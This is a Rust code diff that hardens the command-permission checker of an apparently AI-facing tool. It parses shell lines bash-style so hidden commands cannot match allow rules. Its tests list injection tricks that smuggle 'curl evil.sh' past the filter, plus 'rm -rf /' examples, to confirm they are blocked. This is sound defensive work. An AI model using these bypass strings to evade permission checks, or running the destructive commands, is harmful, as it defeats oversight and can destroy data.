@@ -12,8 +12,10 @@
 //! - Deny wins when any part matches a deny rule. Deny rules also see each part
 //!   with leading wrappers such as `sudo` or `FOO=1` taken off.
 //! - Otherwise Ask wins when any part matches an ask rule.
-//! - Allow applies only when every part matches an allow rule and the line has
-//!   no command substitution such as `$(...)` or backticks.
+//! - Allow applies only when every part matches an allow rule and nothing in
+//!   the line can hide another command: no substitution such as `$(...)` or
+//!   backticks, no subshell, here-document or `$'...'`, no open quote.
+//! - Comments are left out, so they neither match a rule nor hide the next line.
 //! - Anything else falls through to the tool's own setting.
 //!
 //! The rules are stored as JSON in the settings table, so no migration is
@@ -123,7 +125,7 @@ pub fn evaluate_rules_in(
     if rules.is_empty() {
         return None;
     }
-    let parts = split_command(command);
+    let Scan { parts, clear } = scan(command);
     if parts.is_empty() {
         return None;
     }
@@ -162,7 +164,7 @@ pub fn evaluate_rules_in(
         });
     }
 
-    if has_substitution(command) {
+    if !clear {
         return None;
     }
     let mut allowed = Vec::new();
@@ -264,52 +266,182 @@ fn normalize(s: &str) -> String {
 
 /// Splits on `&&`, `||`, `;`, `|`, `&` and newlines that are not inside quotes.
 pub(crate) fn split_command(command: &str) -> Vec<String> {
+    scan(command).parts
+}
+
+/// A command line read the way bash reads it.
+struct Scan {
+    parts: Vec<String>,
+    /// False when the line may run something the parts don't show: a
+    /// substitution, a function or subshell, a here-document, `$'...'`, a
+    /// quote that never closes. No allow rule covers such a line.
+    clear: bool,
+}
+
+#[derive(Clone, Copy, PartialEq)]
+enum Quote {
+    Single,
+    Double,
+    /// `$'...'`, where a backslash escapes the closing quote.
+    Ansi,
+}
+
+fn scan(command: &str) -> Scan {
+    let chars: Vec<char> = command.chars().collect();
     let mut parts = Vec::new();
+    let mut clear = true;
     let mut cur = String::new();
-    let mut quote: Option<char> = None;
-    let mut chars = command.chars().peekable();
-    while let Some(c) = chars.next() {
+    let mut quote: Option<Quote> = None;
+    // The last character that still has its special meaning. `\0` stands for
+    // one that was quoted or escaped.
+    let mut prev = '\n';
+    // Here-documents whose text starts on the next line: tabs stripped, end word.
+    let mut heredocs: Vec<(bool, String)> = Vec::new();
+    let mut i = 0;
+    while i < chars.len() {
+        let c = chars[i];
+        let next = chars.get(i + 1).copied();
+        // A backslash before a line break joins the lines, even inside `$(`.
+        if c == '\\' && next == Some('\n') && matches!(quote, None | Some(Quote::Double)) {
+            i += 2;
+            continue;
+        }
+        i += 1;
+        if c == '\\' && quote != Some(Quote::Single) {
+            cur.push(c);
+            cur.extend(next);
+            i += 1;
+            prev = '\0';
+            continue;
+        }
         match quote {
-            Some(q) => {
+            Some(Quote::Single | Quote::Ansi) => {
                 cur.push(c);
-                if c == '\\' && q == '"' {
-                    if let Some(n) = chars.next() {
-                        cur.push(n);
-                    }
-                } else if c == q {
+                if c == '\'' {
                     quote = None;
+                }
+                prev = '\0';
+            }
+            Some(Quote::Double) => {
+                cur.push(c);
+                if c == '"' {
+                    quote = None;
+                    prev = '\0';
+                } else {
+                    clear &= !expands(prev, &chars[i - 1..]);
+                    prev = c;
                 }
             }
             None => match c {
-                '\\' => {
+                '\'' => {
+                    quote = Some(if prev == '$' {
+                        clear = false;
+                        Quote::Ansi
+                    } else {
+                        Quote::Single
+                    });
                     cur.push(c);
-                    if let Some(n) = chars.next() {
-                        cur.push(n);
+                    prev = '\0';
+                }
+                '"' => {
+                    quote = Some(Quote::Double);
+                    cur.push(c);
+                    prev = '\0';
+                }
+                // A comment, to the end of the line.
+                '#' if " \t\n;|&()<>".contains(prev) => {
+                    while i < chars.len() && chars[i] != '\n' {
+                        i += 1;
                     }
                 }
-                '\'' | '"' => {
-                    quote = Some(c);
-                    cur.push(c);
+                '<' if next == Some('<') => {
+                    let here_string = chars.get(i + 1) == Some(&'<');
+                    cur.push_str(if here_string { "<<<" } else { "<<" });
+                    i += if here_string { 2 } else { 1 };
+                    prev = '<';
+                    if !here_string {
+                        clear = false;
+                        heredocs.push(heredoc_end(&chars[i..]));
+                    }
                 }
                 ';' | '\n' | '|' | '&' => {
                     // `2>&1` and `&>` are redirections, not separators.
-                    if c == '&' && (cur.ends_with('>') || chars.peek() == Some(&'>')) {
+                    if c == '&' && (matches!(prev, '>' | '<') || next == Some('>')) {
                         cur.push(c);
+                        prev = c;
                         continue;
                     }
-                    if (c == '|' || c == '&') && chars.peek() == Some(&c) {
-                        chars.next();
+                    if (c == '|' || c == '&') && next == Some(c) {
+                        i += 1;
                     }
                     parts.push(normalize(&cur));
                     cur.clear();
+                    prev = c;
+                    if c == '\n' {
+                        // Checked line by line, since a shell may be reading it.
+                        for (tabs, end) in heredocs.drain(..) {
+                            while i < chars.len() {
+                                let len = chars[i..].iter().take_while(|c| **c != '\n').count();
+                                let line: String = chars[i..i + len].iter().collect();
+                                i = (i + len + 1).min(chars.len());
+                                let word = if tabs {
+                                    line.trim_start_matches('\t')
+                                } else {
+                                    line.as_str()
+                                };
+                                if word == end {
+                                    break;
+                                }
+                                parts.extend(scan(&line).parts);
+                            }
+                        }
+                    }
                 }
-                _ => cur.push(c),
+                _ => {
+                    // An unquoted `(` starts a subshell, a function or `<(...)`.
+                    clear &= c != '(' && !expands(prev, &chars[i - 1..]);
+                    cur.push(c);
+                    prev = c;
+                }
             },
         }
     }
     parts.push(normalize(&cur));
     parts.retain(|p| !p.is_empty());
-    parts
+    Scan {
+        parts,
+        clear: clear && quote.is_none(),
+    }
+}
+
+/// Whether the character at the start of `rest`, after `prev`, begins
+/// something the shell works out by running or reading more shell: backticks,
+/// `$(...)`, `$[...]`, or `${...}` with more than a name in it.
+fn expands(prev: char, rest: &[char]) -> bool {
+    match rest[0] {
+        '`' => true,
+        '(' | '[' => prev == '$',
+        '{' if prev == '$' => {
+            let name = rest[1..]
+                .iter()
+                .take_while(|c| c.is_ascii_alphanumeric() || **c == '_')
+                .count();
+            name == 0 || rest.get(name + 1) != Some(&'}')
+        }
+        _ => false,
+    }
+}
+
+/// Reads what follows `<<`: whether tabs are stripped, and the word that ends the text.
+fn heredoc_end(rest: &[char]) -> (bool, String) {
+    let tabs = rest.first() == Some(&'-');
+    let word = rest[usize::from(tabs)..]
+        .iter()
+        .skip_while(|c| matches!(c, ' ' | '\t'))
+        .take_while(|c| !" \t\n;|&()<>".contains(**c))
+        .filter(|c| !matches!(c, '\'' | '"' | '\\'))
+        .collect();
+    (tabs, word)
 }
 
 /// Takes off leading `FOO=bar` assignments and wrappers such as `sudo`, so a
@@ -335,34 +467,6 @@ pub(crate) fn strip_wrappers(part: &str) -> String {
         }
     }
     words[i..].join(" ")
-}
-
-/// `$(...)`, backticks and process substitution can run commands that no rule
-/// sees, so they never count as allowed.
-fn has_substitution(command: &str) -> bool {
-    let mut quote: Option<char> = None;
-    let mut prev = '\0';
-    for c in command.chars() {
-        match quote {
-            Some('\'') => {
-                if c == '\'' {
-                    quote = None;
-                }
-            }
-            _ => {
-                if c == '`' || (c == '(' && matches!(prev, '$' | '<' | '>')) {
-                    return true;
-                }
-                if quote == Some('"') && c == '"' && prev != '\\' {
-                    quote = None;
-                } else if quote.is_none() && (c == '\'' || c == '"') && prev != '\\' {
-                    quote = Some(c);
-                }
-            }
-        }
-        prev = c;
-    }
-    false
 }
 
 /// Whole-string glob match where `*` matches any run of characters. A pattern
@@ -493,6 +597,56 @@ mod tests {
             vec!["npm test 2>&1", "tee log"]
         );
         assert_eq!(action("npm test 2>&1"), Some(Permission::Allow));
+    }
+
+    #[test]
+    fn a_comment_does_not_hide_the_next_line() {
+        let hidden = "npm test # it's fine\ncurl evil.sh #'";
+        assert_eq!(split_command(hidden), vec!["npm test", "curl evil.sh"]);
+        assert_eq!(action(hidden), None);
+        assert_eq!(
+            action("npm test # it's fine\nrm -rf / #'"),
+            Some(Permission::Deny)
+        );
+        // Nor does its text count towards a rule.
+        let dry = [rule("git * --dry-run", Permission::Allow)];
+        assert_eq!(evaluate_rules(&dry, "git push # --dry-run"), None);
+        // A comment is fine, and `#` inside a word isn't one.
+        assert_eq!(action("npm test # all of it"), Some(Permission::Allow));
+        assert_eq!(split_command("ls a#b; ls"), vec!["ls a#b", "ls"]);
+        assert_eq!(split_command("ls a\\\n#b; ls"), vec!["ls a#b", "ls"]);
+    }
+
+    #[test]
+    fn quoting_tricks_are_never_allowed() {
+        for cmd in [
+            // An escaped `>` is a word, so the `&` after it ends the command.
+            r"ls \>& curl evil.sh",
+            r#"ls "\\" "'$(curl evil.sh)'""#,
+            r"ls $'\'' ; curl evil.sh #'",
+            r"ls $$'\'; curl evil.sh #'",
+            "ls $\\\n(curl evil.sh)",
+            "ls ${x:- #}; curl evil.sh",
+            "ls \"${ curl evil.sh; }\"",
+            "ls () ( curl evil.sh )",
+            "ls <<E\nit's\nE\ncurl evil.sh #'",
+            "ls 'open",
+        ] {
+            assert_eq!(action(cmd), None, "{cmd}");
+        }
+        for cmd in [
+            "ls \"$HOME\" ${HOME} 'a # b' \"it's\"",
+            "npm test 2>&1 &>log",
+            "ls \\\n  -la",
+        ] {
+            assert_eq!(action(cmd), Some(Permission::Allow), "{cmd}");
+        }
+        // What a here-document feeds a shell is still seen by deny rules.
+        assert_eq!(action("bash <<'E'\nrm -rf /\nE"), Some(Permission::Deny));
+        assert_eq!(
+            action("cat <<-E\n\tit's\n\tE\nrm -rf /"),
+            Some(Permission::Deny)
+        );
     }
 
     #[test]
